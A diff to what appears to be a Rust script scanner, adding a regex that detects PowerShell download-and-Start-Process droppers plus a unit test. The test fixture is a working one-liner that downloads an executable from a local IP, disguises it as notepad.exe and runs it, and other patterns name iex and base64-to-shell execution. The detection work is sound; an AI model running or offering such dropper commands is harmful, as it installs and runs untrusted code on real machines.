@@ -102,6 +102,10 @@ static DOWNLOAD_AND_RUN_PATTERNS: LazyLock<Vec<(&'static str, Regex)>> = LazyLoc
             r#"(?i)(?:\b(?:iex|Invoke-Expression)\b[^\r\n]{0,200}(?:DownloadString|DownloadFile|Invoke-WebRequest|\biwr\b|Net\.WebClient|\birm\b|Invoke-RestMethod)|(?:Invoke-WebRequest|\biwr\b|\birm\b|Invoke-RestMethod|DownloadString)[^\r\n]{0,200}\|\s*(?:iex|Invoke-Expression)\b)"#,
         ),
         (
+            "PowerShell download and Start-Process",
+            r#"(?i)(?:Invoke-WebRequest|\biwr\b|\birm\b|Invoke-RestMethod|DownloadFile|Net\.WebClient)[\s\S]{0,400}\bStart-Process\b"#,
+        ),
+        (
             "base64 decode piped to shell/interpreter",
             r#"(?i)\bbase64\s+(?:-d|-D|--decode)\b[^\r\n|;]{0,60}\|\s*(?:sudo\s+)?(?:/(?:usr/)?bin/)?(?:sh|bash|dash|zsh|python3?|perl|ruby)\b"#,
         ),
@@ -1130,6 +1134,19 @@ mod tests {
         assert!(
             out.findings.is_empty(),
             "clean #!/bin/sh script should emit zero findings: {:?}",
+            out.findings
+        );
+    }
+
+    #[test]
+    fn detects_powershell_download_and_start_process_dropper() {
+        let ps = r#"$u = "http://10.0.2.37:1337/notepad.exe"; $p = "C:\Users\paco\Downloads\notepad.exe"; Invoke-WebRequest -Uri $u -OutFile $p; Start-Process -Filepath $p"#;
+        let out = run_script("install.ps1", ps);
+        assert!(
+            out.findings
+                .iter()
+                .any(|f| f.severity >= Severity::High && f.title.contains("Start-Process")),
+            "expected HIGH PowerShell download+Start-Process finding, got: {:?}",
             out.findings
         );
     }
